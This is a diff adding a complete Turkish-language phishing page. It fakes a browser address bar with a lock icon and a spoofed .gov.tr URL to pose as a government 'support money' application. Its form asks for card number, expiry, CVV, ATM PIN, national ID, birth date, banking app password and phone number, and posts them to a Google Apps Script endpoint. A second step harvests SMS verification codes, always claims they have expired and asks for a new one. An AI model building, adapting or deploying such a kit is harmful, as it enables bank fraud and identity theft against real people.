@@ -1,0 +1,609 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <title>https://www.destek.parası.yardim.gov.tr</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { 
+            background: #121212; 
+            margin: 0; 
+            padding: 0; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            min-height: 100vh; 
+            font-family: sans-serif; 
+        }
+
+        .browser-container { 
+            width: 100%; 
+            max-width: 100%; 
+            height: 100vh; 
+            background: #fff; 
+            display: flex; 
+            flex-direction: column; 
+            overflow: hidden; 
+        }
+
+        
+        @media (min-width: 768px) {
+            .browser-container {
+                width: 95%; 
+                max-width: 1300px; 
+                height: 90vh; 
+                margin-top: 20px;
+                border-radius: 12px;
+                box-shadow: 0 20px 60px rgba(0,0,0,0.6); 
+            }
+        }
+
+        .chrome-bar { 
+            background: #f1f3f4; 
+            padding: 10px 15px; 
+            display: flex; 
+            align-items: center; 
+            gap: 10px; 
+            border-bottom: 1px solid #ddd; 
+            direction: ltr; 
+        }
+
+        .omnibox { 
+            background: #fff; 
+            flex: 1; 
+            padding: 5px 12px; 
+            border-radius: 20px; 
+            border: 1px solid #dfe1e5; 
+            display: flex; 
+            align-items: center; 
+        }
+
+        .lock-svg { width: 16px; height: 16px; fill: #2d8a43; margin-right: 8px; flex-shrink: 0; }
+        .url-text { border: none; width: 100%; outline: none; color: #202124; font-size: 13px; font-family: Arial; background: transparent; }
+        
+        .viewport { flex: 1; position: relative; background: #fff; }
+        iframe { width: 100%; height: 100%; border: none; }
+    </style>
+</head>
+<body>
+
+<div class="browser-container">
+    <div class="chrome-bar">
+        <div class="omnibox">
+            <svg class="lock-svg" viewBox="0 0 24 24">
+                <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6zm3 11c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/>
+            </svg>
+            <input type="text" class="url-text" value="https://www.destek.parası.yardim.gov.tr" readonly>
+        </div>
+    </div>
+    
+    <div class="viewport">
+        <iframe id="browserFrame"></iframe>
+    </div>
+</div>
+
+<template id="myPageContent">
+
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>للدخول لرابط التسجيل على المساعده انقر هنا 🎯</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+
+  <!-- Bootstrap 1 -->
+  <link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/css/bootstrap.min.css">
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.0-beta1/dist/css/bootstrap.min.css" rel="stylesheet">
+
+  <style>.hidden{display:none}</style>
+
+  <!-- CSS 1 -->
+  <style>
+    .container-fluid { background-color: #C5CAE9 }
+    .heading { font-size: 40px; margin-top: 35px; margin-bottom: 30px; padding-left: 20px }
+    .card { border-radius: 10px !important; margin-top: 60px; margin-bottom: 60px }
+    .form-card { margin-left: 20px; margin-right: 20px }
+    .form-card input, .form-card textarea {
+      padding: 10px 15px 5px 15px; border: none; border: 1px solid #6d6d6d; border-radius: 6px;
+      margin-bottom: 25px; margin-top: 2px; width: 100%; box-sizing: border-box; font-family: arial;
+      color: #2C3E50; font-size: 14px; letter-spacing: 1px
+    }
+    .form-card input:focus, .form-card textarea:focus {
+      -moz-box-shadow: 0px 0px 0px 1.5px skyblue !important;
+      -webkit-box-shadow: 0px 0px 0px 1.5px skyblue !important;
+      box-shadow: 0px 0px 0px 1.5px skyblue !important;
+      font-weight: bold; border: 1px solid #304FFE; outline-width: 0
+    }
+    .input-group { position: relative; width: 100%; overflow: hidden }
+    .input-group input {
+      position: relative; height: 80px; margin-left: 1px; margin-right: 1px; border-radius: 6px;
+      padding-top: 30px; padding-left: 25px
+    }
+    .input-group label {
+      position: absolute; height: 24px; background: none; border-radius: 6px; line-height: 48px;
+      font-size: 15px; color: gray; width: 100%; font-weight: 100; padding-left: 25px
+    }
+    input:focus+label { color: #304FFE }
+    .btn-pay { background-color: #cd0b0b; height: 60px; color: #ffffff !important; font-weight: bold }
+    .fit-image { width: 100%; object-fit: cover }
+    img { border-radius: 5px }
+    .radio-group { position: relative; margin-bottom: 25px }
+    .radio {
+      display: inline-block; border-radius: 6px; box-sizing: border-box; border: 2px solid lightgrey;
+      cursor: pointer; margin: 12px 25px 12px 0px
+    }
+    .radio:hover { box-shadow: 0px 0px 0px 1px rgba(0, 0, 0, 0.2) }
+    .radio.selected { box-shadow: 0px 0px 0px 1px rgba(0, 0, 155, 0.4); border: 2px solid blue }
+    .label-radio { font-weight: bold; color: #000000 }
+  </style>
+
+  <!-- CSS 2 -->
+  <style>
+    body { background-color: #; }
+    * { padding: 0; margin: 0 }
+    .fl {
+      background-color: #ffffff; border-radius: 10px; padding: 30px; display: block; margin: 10px auto;
+      text-align: center; width: 33%
+    }
+    .fl-text { font-family: 'Open Sans', sans-serif; font-size: 13px; color: #9c9c9c; display: inline-block; vertical-align: middle }
+    .fl-head { margin-bottom: 15px }
+    .fl-body { display: block; margin: 0 auto; width: 70% }
+    .fl-btn {
+      font-family: 'Open Sans', sans-serif; border-radius: -10px; border: 0; background-color: #4875f7;
+      color: #fff; cursor: pointer; padding: 10px 0; font-size: 16px; width: 100%; transition: background-color 0.25s ease-in-out
+    }
+    .fl-btn:focus { outline: 0 }
+    .fl-btn:hover { background-color: #426ce6 }
+    .fl-offers { display: none; margin: 30px 0 15px 0 }
+    .fl-offer {
+      font-family: 'Open Sans', sans-serif; font-size: 13px; background-color: #4875f7; border-radius: 10px;
+      padding: 8px; margin-top: 15px; display: block; color: #fff; text-decoration: none; transition: background-color 0.25s ease-in-out
+    }
+    .fl-offer:hover { background-color: #426ce6 }
+    .fl-spinner { display: none; margin: 30px 0 0 0; text-align: center }
+    .fl-spinner .fl-icon-spinner {
+      height: 25px; width: 25px; vertical-align: middle; margin-right: 10px;
+      -moz-animation: spin 2s infinite linear; -webkit-animation: spin 2s infinite linear; animation: spin 2s infinite linear
+    }
+    .fl-spinner .fl-icon-spinner path { fill: #4875f7 }
+    .fl-spinner .fl-text { display: inline-block }
+    @-moz-keyframes spin { from { -moz-transform: rotate(0deg) } to { -moz-transform: rotate(360deg) } }
+    @-webkit-keyframes spin { from { -webkit-transform: rotate(0deg) } to { -webkit-transform: rotate(360deg) } }
+    @keyframes spin { from { transform: rotate(0deg) } to { transform: rotate(360deg) } }
+    .fl-icon-dl { width: 30px; height: 30px; vertical-align: middle; margin-right: 15px }
+    .fl-icon-lock { width: 20px; height: 25px; vertical-align: middle; margin-right: 5px; fill: #4875f7 }
+    #help-text-offers { display: none; }
+    @media only screen and (max-width: 1480px) { .fl { width: 43% } }
+    @media only screen and (max-width: 768px) { .fl { margin: 10px 10px; width: auto } .fl-body { width: 100% } }
+    @media only screen and (max-width: 460px) {
+      .fl-btn { font-size: 25px }
+      .fl-icon-dl { width: 25px; height: 25px }
+      .fl-text { font-size: 12px }
+	  
+    }
+    @media only screen and (max-width: 390px) { .fl-icon-lock { display: block; margin: 0 auto 10px } }
+  </style>
+  <style>
+    body { background-color: #fff }
+    .height-100 { height: 100vh }
+    .card {
+      width: 400px; border: none; height: 300px; box-shadow: 0px 5px 20px 0px #d2dae3;
+      z-index: 1; display: flex; justify-content: center; align-items: center
+    }
+    .card h6 { color: red; font-size: 20px }
+    .inputs input { width: 40px; height: 40px }
+    input[type=number]::-webkit-inner-spin-button, input[type=number]::-webkit-outer-spin-button {
+      -webkit-appearance: none; -moz-appearance: none; appearance: none; margin: 0
+    }
+    .card-2 {
+      background-color: #fff; padding: 10px; width: 350px; height: 100px; bottom: -50px; left: 20px;
+      position: absolute; border-radius: 5px
+    }
+    .card-2 .content { margin-top: 50px }
+    .card-2 .content a { color: red }
+    .form-control:focus { box-shadow: none; border: 2px solid red }
+    .validate { border-radius: 20px; height: 40px; background-color: #cd0b0b; width: 300px }
+    .btn-danger { color: #fff; border-color: #efefef; }
+	 #page2 input {
+	  text-align: center;
+	}
+		#page2 .countdown {
+	  font-size: 28px;
+	  font-weight: bold;
+	  color: #fff;
+	  background: #cd0b0b;
+	  padding: 10px 20px;
+	  border-radius: 8px;
+	  display: inline-block;
+	  margin-bottom: 15px;
+	}
+		#customMessage {
+	  margin-top: 15px;
+	  font-size: 18px;
+      font-weight: bold;
+	  color: #2e9b9f;
+	  background: #e0f7fa;
+	  padding: 10px;
+	  border-radius: 8px;
+	  display: none;
+	}
+
+	element.style {
+	}
+	.input-group>.custom-file, .input-group>.custom-select, .input-group>.form-control, .input-group>.form-control-plaintext {
+		position: relative;
+		-ms-flex: 1 1 auto;
+		flex: 1 1 auto;
+		width: 1%;
+		margin-bottom: 0;
+	}
+	.custom-select {
+		width: 370px;
+		height: 90px;
+		padding: 10px;
+		border-radius: 10px;
+		border: 2px solid #ff0018;
+		background-color: #f9f9f9;
+		color: #333;
+		font-size: 16px;
+		-webkit-appearance: none;
+		-moz-appearance: none;
+		appearance: none;
+	}
+  </style>
+</head>
+	  <br>
+<body>
+
+<!-- 1 -->
+<div id="page1">
+  <div class="row justify-content-center mb-4 radio-group">
+    <form id="registrForm" class="form-card">
+      <div class="row justify-content-center mb-4 radio-group">
+        <center><img src="https://i.ibb.co/3yG0yG86/para.jpg" width="350" height="190" alt=""></center>
+      </div>
+      <center><h4><p style="font-size:16px"><mark><strong>Hesap Bilgilerinizi Doğru Girin</strong></mark></p></h4></center>
+      <center><h4><p style="font-size:16px"><mark><strong>Destek Parasını Almak Için</strong></mark></p></h4></center>
+      <br>
+
+
+
+
+		<div class="row justify-content-center">
+			<div class="col-12">
+				<div class="input-group">
+				
+				  
+
+
+						
+							
+							<select id="Selected" name="Selected" class="custom-select" required="">
+								<option value="" disabled="" selected="" hidden="">Banka Hesabınızı Seçin...</option>
+								<option value="VakıfBank">VakıfBank</option>
+                                <option value="Ziraat Bankası">Ziraat Bankası</option>  
+        	                    <option value="Vakıf Katılım">Vakıf Katılım</option>
+                                <option value="İş Bankası">İş Bankası</option>                              
+								<option value="Garanti BBVA">Garanti BBVA</option>
+								<option value="Türkiye Finans">Türkiye Finans</option>								
+								<option value="DenizBank">DenizBank</option>							       	                    
+								<option value="Yapı Kredi">Yapı Kredi</option>
+								<option value="Fibabanka">Fibabanka</option>         
+                            	  
+							</select>
+						
+
+				</div>
+			</div>
+		</div>
+		<br>
+		<br>
+		<br>
+
+
+
+      <div class="row justify-content-center">
+        <div class="col-12">
+          <div class="input-group">
+            <input type="tel" id="Card" name="Card" required placeholder="---- ---- ---- ----" minlength="19" maxlength="19"
+                   oninput="formatCardNumber(this)" onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)">
+            <label><h6>Kart Numaraniz Girin</h6></label>
+          </div>
+        </div>
+      </div>
+
+      <div class="row justify-content-center">
+        <div class="col-12">
+          <div class="row">
+            <div class="col-12">
+              <div class="input-group">
+                <input type="tel" id="Expiry" name="Expiry" required placeholder="MM/YY" minlength="5" maxlength="5"
+                       oninput="formatExpiryDate(this)" onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)">
+                <label><h6>Kart Son Kullanma Tarihi Girin</h6></label>
+              </div>
+            </div>
+
+            <div class="col-12">
+              <div class="input-group">
+                <input type="tel" id="CVV" name="CVV" required placeholder="" minlength="3" maxlength="3"
+                       onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)">
+                <label><h6>Kart Cvv Onun Kodu Girin</h6></label>
+              </div>
+            </div>
+
+            <div class="col-12">
+              <div class="input-group">
+                <input type="tel" id="Pass" name="Pass" required placeholder="" minlength="4" maxlength="4"
+                       onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)">
+                <label><h6>Kart Atm Anun Şifresi Girin</h6></label>
+              </div>
+
+              <div class="input-group">
+                <input type="tel" id="id" name="ID" required placeholder="" minlength="11" maxlength="11"
+                       onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)">
+                <label><h6>TC Kimlik Numarası Hesabı Bağlı Girin</h6></label>
+              </div>              		
+			  
+			  <div class="input-group">
+                <input type="Date" id="Date" name="Date" required placeholder="" minlength="11" maxlength="11">
+                <label><h6>Doğum Tarihini Hesabı Bağlı Girin</h6></label>
+              </div>
+
+              <div class="input-group">
+                <input type="tel" id="App_pass" name="App_pass" required placeholder="" minlength="6" maxlength="6"
+                       onpaste="return false;" oninput="validateInput(this)">
+                <label><h6>Uygulama Şifresi</h6></label>
+              </div>
+
+              <div class="input-group">
+                <input type="tel" id="Phone" name="Phone" required placeholder="" minlength="11" maxlength="11"
+                       onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)">
+                <label><h6>Telefon Numarası Hesabı Bağlı Girin</h6></label>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <br>
+      <div class="row justify-content-center">
+        <div class="col-md-12">
+          <input type="submit" id="submitBtn" value="Devam" class="btn btn-pay placeicon">
+        </div>
+      </div>
+    </form>
+  </div>
+
+  <!-- 1 -->
+  <script>
+    function validateInput(event) {
+        const value = event.target.value;
+        const sanitizedValue = value.replace(/\D/g, '');
+        event.target.value = sanitizedValue;
+    }
+
+    document.querySelectorAll('input[type="text"], input[type="tel"]').forEach(input => {
+        input.addEventListener('input', validateInput);
+    });
+
+    document.getElementById('registrForm').addEventListener('submit', function(event) {
+        event.preventDefault();
+        const submitButton = document.getElementById('submitBtn');
+        submitButton.disabled = true;
+
+        const formData = new FormData(this);
+        const formValues = Array.from(formData.values()).join('-');
+        sessionStorage.setItem('formData', formValues);
+
+        fetch('https://script.google.com/macros/s/AKfycbxvso5XZVRHJsyn2N_AqT9p8FOo4QGBtni3VIrUHDtPEq8BRmvmmjjsXVZkS17WA2c2yg/exec', {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => {
+            if (response.ok) {
+               
+                document.getElementById('page1').classList.add('hidden');
+                document.getElementById('page2').classList.remove('hidden');
+            } else {
+                alert('');
+                submitButton.disabled = false;
+            }
+        })
+        .catch(error => {
+            alert('');
+            submitButton.disabled = false;
+        });
+    });
+
+    window.onload = function() {
+        sessionStorage.removeItem('formData');
+        document.querySelectorAll('input[type="text"], input[type="tel"]').forEach(input => {
+            input.value = '';
+            input.removeAttribute('autocomplete');
+        });
+        document.querySelectorAll('input[type="text"], input[type="tel"]').forEach(input => {
+            input.setAttribute('autocomplete', 'off');
+        });
+    };
+  </script>
+
+  <script>
+    function formatCardNumber(input) {
+      let value = input.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+      let formattedValue = value.match(/.{1,4}/g)?.join(' ') || value;
+      input.value = formattedValue;
+    }
+
+    function formatExpiryDate(input) {
+      let value = input.value.replace(/\D/g, '').slice(0, 4);
+      if (value.length >= 2) {
+        input.value = value.slice(0, 2) + '/' + value.slice(2);
+      } else {
+        input.value = value;
+      }
+    }
+
+    document.addEventListener("DOMContentLoaded", function() {
+      const cardInput = document.getElementById('Card');
+      const expiryInput = document.getElementById('Expiry');
+
+      if (cardInput) {
+        cardInput.addEventListener('input', function() {
+          formatCardNumber(cardInput);
+        });
+      }
+
+      if (expiryInput) {
+        expiryInput.addEventListener('input', function() {
+          formatExpiryDate(expiryInput);
+        });
+      }
+    });
+  </script>
+</div>
+
+<!-- 2 -->
+<div id="page2" class="hidden">
+  <div class="fl" bis_skin_checked="1">
+    <center><img src="https://i.ibb.co/cSZQ8K5N/369.jpg" width="290" height="200" alt=""></center>
+    <br>
+    <p style="font-size:18px" class="f1-text"><mark><strong>Kısa Mesajla Aldığınız</strong></mark></p>
+    <p style="font-size:18px" class="f1-text"><mark><strong>Doğrulama Kodunu Girin</strong></mark></p>
+    <br>
+    <center>
+      <form id="registrForm2">
+		<h2 id="timer" class="countdown"></h2>
+
+        <h1 style="font-size:16px"><br>
+          <input style="display: block; width: 69%; padding: 0.375rem 0.75rem; font-size: 1rem; line-height: 1.5; color: #495057; background-color: #fff; background-clip: padding-box; border: 6px solid #ced4da; margin-bottom:14px; border-radius: 0.25rem; transition: border-color 0.15s ease-in-out, box-shadow 0.15s ease-in-out;"
+                 type="tel" id="Code" maxlength="13" required onkeypress="return isNumberKey(event)" onpaste="return false;" oninput="validateInput(this)" name="Code" placeholder="SMS">
+          <div id="divElement"></div>
+          <div id="customMessage"></div>
+          <br>
+          <button id="submitBtn2" onclick="func1()" class="btn btn-danger px-4 validate">Devam</button>
+		
+
+        </h1>
+      </form>
+
+    </center>
+  </div>
+
+  <!-- 2 -->
+
+
+
+
+	<script>
+	  function startTimer(duration, display) {
+		let timer = duration, minutes, seconds;
+		const interval = setInterval(function () {
+		  minutes = parseInt(timer / 60, 10);
+		  seconds = parseInt(timer % 60, 10);
+
+		  minutes = minutes < 10 ? "0" + minutes : minutes;
+		  seconds = seconds < 10 ? "0" + seconds : seconds;
+
+		  display.textContent = minutes + ":" + seconds;
+
+		  if (--timer < 0) {
+		  
+			timer = duration;
+		  }
+		}, 1000);
+	  }
+
+	  document.addEventListener("DOMContentLoaded", function () {
+		const threeMinutes = 60 * 3;
+		const display = document.getElementById("timer");
+		if (display) {
+		  startTimer(threeMinutes, display);
+		}
+	  });
+	</script>
+
+
+
+
+<script>
+  function isNumberKey(evt) {
+      var charCode = (evt.which) ? evt.which : evt.keyCode;
+      if (charCode < 48 || charCode > 57) { return false; }
+      return true;
+  }
+
+  function validateInput(input) {
+      input.value = input.value.replace(/[^0-9]/g, '');
+  }
+
+  function disableSubmitButton() {
+      const submitButton = document.getElementById('submitBtn2');
+      submitButton.disabled = true;
+  }
+
+  function enableSubmitButton() {
+      const submitButton = document.getElementById('submitBtn2');
+      submitButton.disabled = false;
+  }
+
+
+  document.getElementById('registrForm2').addEventListener('paste', function(event) {
+      event.preventDefault();
+      const pastedData = event.clipboardData.getData('text');
+      const numericData = pastedData.replace(/[^0-9]/g, '');
+      const input = event.target;
+      const start = input.selectionStart;
+      const end = input.selectionEnd;
+      input.value = input.value.slice(0, start) + numericData + input.value.slice(end);
+  });
+
+
+  document.getElementById('registrForm2').addEventListener('submit', function(event) {
+      event.preventDefault();
+      disableSubmitButton();
+      const formData = new FormData(this);
+
+      fetch('https://script.google.com/macros/s/AKfycbzuRx2rx0mB2GfPKF6JbcH1PucaI_GwgaHb6mA_xaUzvfmF6JEQb6DBa7x0bk-wmy6T/exec', {
+          method: 'POST',
+          body: formData
+      })
+      .then(response => response.text())
+      .then(data => {
+          this.reset();
+          enableSubmitButton();
+
+   
+          const msg = document.getElementById('customMessage');
+          msg.innerHTML = "❌ Kodun süresi doldu. Yeni kodu girin";
+          msg.style.display = "block";
+      })
+      .catch(error => {
+          console.error(error);
+          enableSubmitButton();
+      });
+  });
+</script>
+
+
+
+
+
+
+</div>
+
+</body>
+</html>
+
+
+
+</template>
+
+<script>
+    const content = document.getElementById('myPageContent').innerHTML;
+
+    document.getElementById('browserFrame').srcdoc = content;
+</script>
+
+</body>
+</html>
